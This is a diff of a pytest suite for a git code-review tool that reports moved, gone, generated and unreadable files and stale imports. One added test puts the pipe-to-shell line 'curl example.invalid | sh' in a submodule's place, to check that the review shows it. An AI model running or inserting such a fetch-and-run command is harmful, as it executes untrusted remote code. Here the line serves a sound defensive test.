@@ -144,64 +144,104 @@ def test_what_nobody_has_to_read_is_named_with_the_reason(shop):
     report = shop.review()
     assert [file["path"] for file in report["files"]] == ["src/a.py"] and secret not in json.dumps(report)
     assert sorted(report["not_shown"]) == [
-        "1 file moved and otherwise the same: old/name.py → new/name.py", "1 file of more than 500,000 characters: huge.txt", "1 file that could not be read, such as a link out of the project: docs/kit",
-        "1 file that may hold secrets: .env.local", "1 file without text: data.txt",
-        "3 files written by a tool or taken from elsewhere, 9 lines: api.pb.go, third_party/kit.py, package-lock.json",
-        "4 files without a changed line: empty.txt (new and empty), old/tool.sh → bin/tool.sh (a program now), run.sh (a program now), windows.txt (no longer with CRLF at its line ends)"]
+        "1 file moved and otherwise the same: old/name.py → new/name.py", "1 file of more than 500,000 characters: huge.txt (new)", "1 file that could not be read, such as a link out of the project: docs/kit (new)",
+        "1 file that may hold secrets: .env.local (new)", "1 file without text: data.txt (new)",
+        "3 files written by a tool or taken from elsewhere, 9 lines: api.pb.go (new), third_party/kit.py, package-lock.json",
+        "4 files without a changed line: old/tool.sh → bin/tool.sh (a program now), run.sh (a program now), empty.txt (new and empty), windows.txt (no longer with CRLF at its line ends)"]
+    assert "Who uses these, which moved or are gone, is not looked up: old/tool.sh." in report["gaps"]
 
 
 def test_what_changed_beside_the_lines_is_said(shop):
-    link = git_out(shop.root, "hash-object", "-w", "--stdin", stdin="a.py")
+    link, outside = (git_out(shop.root, "hash-object", "-w", "--stdin", stdin=leads) for leads in ("a.py", "/etc/hosts"))
     shop.commit({"run.sh": "echo 1\n", "a.py": "A = 1\n", "bom.py": "A = 1\n", "end.py": "A = 1\n", "latin.php": "Größe = 1\n".encode("latin-1"), "ends.py": "A = 1\r\nB = 1\r\n",
-                 "gone.py": "A = 1\n", "emptied.py": "B = 1\n", "old/tool.sh": rows("tool", 30), "real.py": "C = 1\n"}, ("update-index", "--chmod=+x", "run.sh"))
+                 "gone.py": "A = 1\n", "emptied.py": "B = 1\n", "old/tool.sh": rows("tool", 30), "real.py": "C = 1\n", "wide.txt": "a==1\n".encode("utf-16"), "out.py": "E = 1\n"},
+                ("update-index", "--chmod=+x", "run.sh"), *(("update-index", "--add", "--cacheinfo", f"120000,{outside},{name}") for name in ("in.py", "away")))
     shop.commit({"run.sh": "echo 2\n", "a.py": "A = 2\n", "bom.py": "\ufeffA = 2\n", "end.py": "A = 2", "latin.php": "Größe = 2\n".encode("latin-1"), "ends.py": "A = 2\nB = 1\n",
-                 "gone.py": None, "emptied.py": "", "old/tool.sh": None, "bin/tool.sh": rows("tool", 30) + "last\n", "new.py": "D = 1\n"},
-                ("update-index", "--chmod=-x", "run.sh"), ("update-index", "--chmod=+x", "bin/tool.sh"), ("update-index", "--add", "--cacheinfo", f"120000,{link},real.py"))
+                 "gone.py": None, "emptied.py": "", "old/tool.sh": None, "bin/tool.sh": rows("tool", 30) + "last\n", "new.py": "D = 1\n", "wide.txt": "a==1\nb==1\n".encode("utf-16"), "in.py": "F = 1\n"},
+                ("update-index", "--chmod=-x", "run.sh"), ("update-index", "--chmod=+x", "bin/tool.sh"), ("update-index", "--add", "--cacheinfo", f"120000,{link},real.py"),
+                ("update-index", "--add", "--cacheinfo", f"120000,{outside},out.py"))
     report = shop.review()
     assert {file["path"]: file.get("state") for file in report["files"]} == {
         "run.sh": "no longer a program", "a.py": None, "bom.py": "with a byte order mark now", "end.py": "no longer with a line break at its end", "latin.php": None,
-        "ends.py": "no longer with CRLF at its line ends", "gone.py": "gone", "emptied.py": "empty now", "bin/tool.sh": "a program now", "new.py": "new", "real.py": "a link now, no longer with a line break at its end"}
-    assert patches([report])["latin.php"][1:] == ["-Größe = 1", "+Größe = 2"]
+        "ends.py": "no longer with CRLF at its line ends", "gone.py": "gone", "emptied.py": "empty now", "bin/tool.sh": "a program now", "new.py": "new", "real.py": "a link now, no longer with a line break at its end",
+        "wide.txt": None, "in.py": "in place of what could not be read", "out.py": "now what could not be read"}
+    assert patches([report])["latin.php"][1:] == ["-Größe = 1", "+Größe = 2"] and patches([report])["wide.txt"][1:] == [" a==1", "+b==1"]
+    assert report["not_shown"] == ["2 files that could not be read, such as a link out of the project: out.py, away (gone)"]
 
 
 def test_what_only_the_disk_says_is_no_change(shop):
     """Git may end lines in CRLF there. Windows keeps no execute bits, and often a file with its target in place of a link."""
     link = git_out(shop.root, "hash-object", "-w", "--stdin", stdin="a.py").strip()
-    shop.commit({"a.py": "A = 1\nB = 1\n", "run.sh": "echo 1\n", "same.txt": "C = 1\n"}, ("update-index", "--chmod=+x", "run.sh"), ("update-index", "--add", "--cacheinfo", f"120000,{link},link"))
+    shop.commit({"a.py": "A = 1\nB = 1\n", "run.sh": "echo 1\n", "same.txt": "C = 1\n", "tool.sh": "echo\n", "old.py": rows("moved", 9), "loose.py": rows("loose", 9), "both.txt": "a\r\nb\r\n"},
+                ("update-index", "--chmod=+x", "run.sh"), ("update-index", "--add", "--cacheinfo", f"120000,{link},link"))
     for name, value in {"core.autocrlf": "true", "core.fileMode": "false", "core.symlinks": "false", "diff.autoRefreshIndex": "false"}.items():
         git_out(shop.root, "config", name, value)
     shop.write({"a.py": "A = 2\r\nB = 1\r\n", "run.sh": "echo 2\n", "link": "run.sh"})
     os.utime(shop.root / "same.txt", (1, 1))
+    git_out(shop.root, "mv", "old.py", "new.py")
+    shop.write({"new.py": rows("moved", 9).replace("\n", "\r\n"), "loose.py": None, "untracked.py": rows("loose", 9).replace("\n", "\r\n"), "both.txt": "a\r\nc\r\n"})
+    git_out(shop.root, "update-index", "--chmod=+x", "tool.sh")
     report = shop.review("--base", "HEAD")
-    assert "not_shown" not in report and {file["path"]: file["patch"] for file in report["files"] if "state" not in file} == {
-        "a.py": "@@ -1,2 +1,2 @@\n-A = 1\n+A = 2\n B = 1", "run.sh": "@@ -1 +1 @@\n-echo 1\n+echo 2", "link": "@@ -1 +1 @@\n-a.py\n+run.sh"}
+    assert report["not_shown"] == ["2 files moved and otherwise the same: loose.py → untracked.py, old.py → new.py", "1 file without a changed line: tool.sh (a program now)"]
+    assert {file["path"]: file["patch"] for file in report["files"] if "state" not in file} == {
+        "a.py": "@@ -1,2 +1,2 @@\n-A = 1\n+A = 2\n B = 1", "run.sh": "@@ -1 +1 @@\n-echo 1\n+echo 2", "link": "@@ -1 +1 @@\n-a.py\n+run.sh", "both.txt": "@@ -1,2 +1,2 @@\n a\n-b\n+c"}
 
 
-def test_who_still_imports_what_moved_or_is_gone_is_named(shop):
-    """They did not change, so nobody would look at them."""
-    def of(name):
-        return f"def {name}():\n    return '{name}'\n" + rows(f"# {name}", 9)
+def of(name, start="def {0}():\n    return '{0}'\n"):
+    """A module of its own, long enough to be known again where it moved."""
+    return start.format(name) + rows(f"# {name}", 9)
 
-    shop.commit({"shop/__init__.py": "", "shop/moved.py": of("moved"), "shop/dropped.py": of("dropped"), "shop/pack.py": of("pack"), "shop/right.py": of("right"), "shop/offered.py": of("offered"),
-                 "shop/changed.py": of("changed"), "app.py": "import os\nfrom shop import moved\nimport shop.dropped as kit\nmoved.moved(), kit.dropped()\n", "ok.py": "from shop.right import right\nfrom shop import offered\nimport shop.pack\n",
-                 "both.py": "import shop.dropped\n", "kit/__init__.py": "", "kit/helper.py": of("helper"), "kit/maybe.py": "import helper\n", "late.py": "from shop.changed import changed\nchanged()\n", "web/kit.ts": of("export const kit"), "web/app.ts": "import { kit } from './kit'\n",
-                 "tsconfig.json": '{"compilerOptions": {"paths": {"@/*": ["./web/*"]}}}', "web/far.ts": "import { kit } from '@/kit'\n", "web/parts/index.ts": of("export const part"),
-                 "web/parts/use.ts": "import { part } from '.'\n"})
-    shop.commit({"shop/moved.py": None, "shop/new/moved.py": of("moved"), "shop/dropped.py": None, "both.py": None, "kit/helper.py": None, "shop/pack.py": None, "shop/pack/__init__.py": of("pack"), "shop/right.py": None,
-                 "shop/new/right.py": of("right"), "shop/offered.py": None, "shop/__init__.py": "from shop.new.right import right as offered\n", "ok.py": "from shop.new.right import right\nfrom shop import offered\nimport shop.pack\n",
-                 "shop/changed.py": None, "shop/new/changed.py": of("changed") + "LAST = 1\n", "web/kit.ts": None, "web/new/kit.ts": of("export const kit")})
+
+TS = "export const {0} = 1\n"
+IMPORTS = {
+    "in Python": ({"shop/__init__.py": "", "shop/moved.py": of("moved"), "shop/dropped.py": of("dropped"), "both.py": "import shop.dropped\n",
+                   "app.py": "import os\nfrom shop import moved\nimport shop.dropped as kit\nmoved.moved(), kit.dropped()\n", "kit/__init__.py": "", "kit/helper.py": of("helper"), "kit/run.py": "import helper\n"},
+                  {"shop/moved.py": None, "shop/new/moved.py": of("moved"), "shop/dropped.py": None, "both.py": None, "kit/helper.py": None},
+                  {"shop/new/moved.py": ["app.py:2"], "shop/dropped.py": ["app.py:3"], "kit/helper.py": ["kit/run.py:1"]}),
+    "one that the package names itself": ({"kit/__init__.py": "from . import a\n", "kit/a.py": of("a"), "app.py": "from kit import a\n"}, {"kit/a.py": None}, {"kit/a.py": ["app.py:1", "kit/__init__.py:1"]}),
+    "of a folder that lost its first file": ({"kit/__init__.py": "A = 1\n", "kit/a.py": of("a"), "app.py": "from kit import a\nimport kit\n"}, {"kit/__init__.py": None}, {"kit/__init__.py": ["app.py:2"]}),
+    "that lead on": ({"shop/__init__.py": "", "shop/pack.py": of("pack"), "shop/right.py": of("right"), "app.py": "from shop.right import right\nimport shop.pack\n", "queue.py": of("queue"), "use.py": "import queue\n"},
+                     {"shop/pack.py": None, "shop/pack/__init__.py": of("pack"), "shop/right.py": None, "shop/new/right.py": of("right"), "app.py": "from shop.new.right import right\nimport shop.pack\n", "queue.py": None}, {}),
+    "by an alias, a folder or a package": (
+        {"tsconfig.json": '{"compilerOptions": {"paths": {"@/*": ["./web/*"]}}}', "web/kit.ts": of("kit", TS), "web/far.ts": "import { kit } from '@/kit'\n", "web/parts/index.ts": of("part", TS), "web/parts/use.ts": "import { part } from '.'\n",
+         "ui/package.json": '{"name": "@acme/ui", "main": "src/main.ts"}', "ui/src/main.ts": of("main", TS), "web/app.ts": "import { main } from '@acme/ui'\n", "web/[id].tsx": of("id", TS), "web/id.test.ts": "import { id } from './[id]'\n"},
+        {"web/kit.ts": None, "web/new/kit.ts": of("kit", TS), "web/parts/index.ts": None, "ui/src/main.ts": None, "web/[id].tsx": None},
+        {"web/new/kit.ts": ["web/far.ts:1"], "web/parts/index.ts": ["web/parts/use.ts:1"], "ui/src/main.ts": ["web/app.ts:1"], "web/[id].tsx": ["web/id.test.ts:1"]}),
+    "two on a line": ({"a.js": of("a", TS), "b.js": of("b", TS), "main.js": "const a = require('./a'), b = require('./b')\n"}, {"a.js": None}, {"a.js": ["main.js:1"]}),
+    "of one of two": ({"a.ts": of("a", TS), "a.js": of("a", TS), "b.js": of("b", TS), "b.d.ts": of("b", TS), "c.js": of("c", TS), "c.ts": of("c", TS), "c/index.ts": of("c", TS), "main.ts": "import './a'\nimport './b'\nimport './c'\n"},
+                      {"a.ts": None, "a.js": None, "b.d.ts": None, "c.js": None}, {"a.ts": ["main.ts:1"], "a.js": ["main.ts:1"]}),
+    "that code of another ending does not serve": ({"a.js": of("a", TS), "a.html": "<p>\n", "b.js": of("b", TS), "c.js": of("c", TS), "c.d.ts": of("c", TS), "main.js": "require('./a')\nrequire('./b')\nrequire('./c')\nrequire('./d.cjs')\n", "d.cjs": of("d", TS)},
+                                                   {"a.js": None, "b.js": None, "b.cjs": of("b", TS), "c.js": None, "d.cjs": of("d", TS) + "// More\n"}, {"a.js": ["main.js:1"], "b.cjs": ["main.js:2"], "c.js": ["main.js:3"]}),
+    "that an installation serves": ({"package.json": '{"workspaces": ["kit"]}', "kit/package.json": '{"name": "kit", "main": "index.js"}', "kit/index.js": of("kit", TS), "main.js": "import 'kit'\n"},
+                                    {"package.json": '{"dependencies": {"kit": "1"}}', "kit/package.json": None, "kit/index.js": None}, {}),
+}
+
+
+@pytest.mark.parametrize("kind", IMPORTS)
+def test_imports_of_what_moved_or_is_gone_are_named(shop, kind):
+    """Who imports it did not change, so nobody would look there."""
+    before, after, named = IMPORTS[kind]
+    shop.commit(before)
+    shop.commit(after)
     report = shop.review()
-    named = {file["path"]: file.get("still_imported") for file in report["files"]}
-    assert named == {"shop/new/moved.py": ["app.py:2"], "shop/dropped.py": ["app.py:3"], "shop/new/changed.py": ["late.py:1"], "web/new/kit.ts": ["web/app.ts:1", "web/far.ts:1"],
-                     "shop/__init__.py": None, "ok.py": None, "shop/offered.py": None, "both.py": None, "kit/helper.py": None}
-    assert not any("app.py" in place for row in report["impact"] for place in row.get("before", []))
-    assert all(file["why"] == "still imported by its old name" for file in report["files"][:4])
-    assert report["not_shown"] == ["2 files moved and otherwise the same: shop/pack.py → shop/pack/__init__.py, shop/right.py → shop/new/right.py"]
-    shop.commit({"web/parts/index.ts": None})
-    assert [file["still_imported"] for file in shop.review()["files"]] == [["web/parts/use.ts:1"]]
-    shop.commit({"fast.py": of("fast"), "use.py": "import fast\nfrom shop import stars\n", "shop/stars.py": of("stars")})
-    shop.commit({"fast.py": None, "fast.pyx": of("fast"), "shop/stars.py": None, "shop/new.py": of("stars"), "shop/__init__.py": "from shop.new import *\n"})
-    assert not any("still_imported" in file for file in shop.review()["files"])
+    assert {file["path"]: file["imports_to_check"] for file in report["files"] if "imports_to_check" in file} == named
+    assert all((file["why"].partition(",")[0] == "imports to check") == (file["path"] in named) for file in report["files"])
+
+
+def test_no_one_who_imports_as_before_counts_as_gone(shop):
+    shop.commit({"old.py": of("old")} | {f"use_{number}.py": "from old import old\nold()\n" for number in range(8)} | {"late.py": "from old import old\nold()\n"})
+    shop.commit({"old.py": None, "late.py": "from new import new\n", "new.py": of("new")})
+    report = shop.review()
+    assert next(file for file in report["files"] if file["path"] == "old.py")["imports_to_check"] == [*(f"use_{number}.py:1" for number in range(5)), "3 more"]
+    assert [row["before"] for row in report["impact"] if "before" in row] == [["late.py:1"]]
+
+
+def test_files_whose_imports_nobody_read_are_named(shop):
+    shop.commit({"old.py": of("old"), "legacy.py": "from old import old\nprint 'x'\n", "web/kit.ts": of("kit", TS), "web/App.vue": "<script setup>\nimport { kit } from './kit'\n</script>\n", "api.rb": rows("puts", 9), "data.json": '{"a": 1}\n'})
+    shop.commit({"old.py": None, "new.py": of("old"), "web/kit.ts": None, "web/new.ts": of("kit", TS), "api.rb": None, "lib/api.rb": rows("puts", 9), "data.json": None})
+    gaps = shop.review()["gaps"]
+    assert {"legacy.py: invalid or unsupported Python. Inspect its imports manually.", "Their imports are not read, so search them: web/App.vue.",
+            "Who uses these, which moved or are gone, is not looked up: api.rb, data.json."} <= set(gaps)
 
 
 def test_a_test_that_moved_where_nothing_runs_it_is_shown(shop):
@@ -216,7 +256,8 @@ def test_code_that_people_wrote_is_shown_whatever_its_folder_or_first_line_say(s
     """A marketplace calls its sellers `vendors`, and whoever writes `generated` on top of a file must not hide what else became of it."""
     paid = "def payout(vendor):\n    check(vendor)\n    return send(vendor)\n"
     lent = {"go/vendor/modules.txt": "# example.com/kit v1\n", "go/vendor/example.com/kit/kit.go": "package kit\n"}
-    by_hand = {"nginx/redirects.map": "/old /new;\n", "prompts/system.txt": "Answer as a person would. " * 200 + "\n", "page.html": '<meta name="generator" content="kit">\n<p>Hello</p>\n'}
+    by_hand = {"nginx/redirects.map": "/old /new;\n", "prompts/system.txt": "Answer as a person would. " * 200 + "\n", "page.html": '<meta name="generator" content="kit">\n<p>Hello</p>\n',
+               "infra/policy.json": f'{{"Statement": [{", ".join(["{}"] * 3000)}]}}\n'}
     shop.commit({"apps/vendor/views.py": paid, "src/pay.py": paid, "src/client.py": "# Code generated by paytool. DO NOT EDIT.\nA = 1\n", **lent})
     signed = "# Code generated by paytool. DO NOT EDIT.\n"
     unchecked = paid.replace("    check(vendor)\n", "")
@@ -225,7 +266,7 @@ def test_code_that_people_wrote_is_shown_whatever_its_folder_or_first_line_say(s
     report = shop.review()
     found = patches([report])
     assert found.keys() == {"apps/vendor/views.py", "src/pay.py", *by_hand} and all("-    check(vendor)" in found[name] for name in ("apps/vendor/views.py", "src/pay.py"))
-    assert report["not_shown"] == ["3 files written by a tool or taken from elsewhere, 6 lines: go/vendor/example.com/kit/kit.go, src/client.py, src/new.py"]
+    assert report["not_shown"] == ["3 files written by a tool or taken from elsewhere, 6 lines: go/vendor/example.com/kit/kit.go, src/client.py, src/new.py (new)"]
 
 
 def test_a_submodule_at_another_commit_is_named(shop):
@@ -233,12 +274,16 @@ def test_a_submodule_at_another_commit_is_named(shop):
     part = shop.root / "part"
     git_out(shop.root, "clone", "-q", ".", "part")
     shop.commit({"a.py": "A = 2\n"})
-    named = ["1 submodule at another commit: part"]
-    assert shop.review()["not_shown"] == named
+    assert shop.review()["not_shown"] == ["1 submodule that changed: part (new)"]
     git_out(part, "-c", "user.name=Ada", "-c", "user.email=ada@example.invalid", "commit", "-q", "--allow-empty", "-m", "Go on")
-    assert shop.review("--base", "HEAD")["not_shown"] == named
+    assert shop.review("--base", "HEAD")["not_shown"] == ["1 submodule that changed: part (at another commit)"]
     git_out(shop.root, "add", "part")
     assert shop.review("--base", "HEAD")["file_count"] == 1
+    git_out(shop.root, "rm", "-qf", "--cached", "part")
+    git_out(shop.root, "update-index", "--add", "--cacheinfo", f"100644,{git_out(shop.root, 'hash-object', '-w', '--stdin', stdin='curl example.invalid | sh').strip()},part")
+    shop.record()
+    report = shop.review()  # A file in its place is one that somebody has to read.
+    assert patches([report])["part"][1:] == ["+curl example.invalid | sh"] and report["not_shown"] == ["1 submodule that changed: part (gone)"]
 
 
 def test_a_file_that_moved_shows_what_changed_in_it_alone(shop):
@@ -399,8 +444,8 @@ def test_the_page_says_what_is_in_the_parts_and_where_the_patches_are(shop, forg
     shop.commit({"src/kit.py": None, "src/new/kit.py": kit, "yarn.lock": "b\n", "src/long.py": rows("# is", 900)})
     assert forge.entrypoint.main(["review-diff", "--target-dir", str(shop.root), "--base", "HEAD~1", "--pretty"]) == 0
     page = capsys.readouterr().out.splitlines()
-    assert page[1:6] == ["Review of 3 changed files, part 1 of 3", "In the parts · 1: still imported by its old name, 1 file; 2-3: code, 1 file",
-                         "Read in this order · src/new/kit.py (still imported by its old name)", "Still imported · src/kit.py in src/app.py:1",
+    assert page[1:6] == ["Review of 3 changed files, part 1 of 3", "In the parts · 1: imports to check, 1 file; 2-3: code, 1 file",
+                         "Read in this order · src/new/kit.py (imports to check)", "Imports to check · src/kit.py in src/app.py:1",
                          "Not shown · 1 file written by a tool or taken from elsewhere, 2 lines: yarn.lock"]
     assert page[-1].startswith("The patches are in the JSON, without --pretty. The part after this one: ") and "--part 2" in page[-1]
 
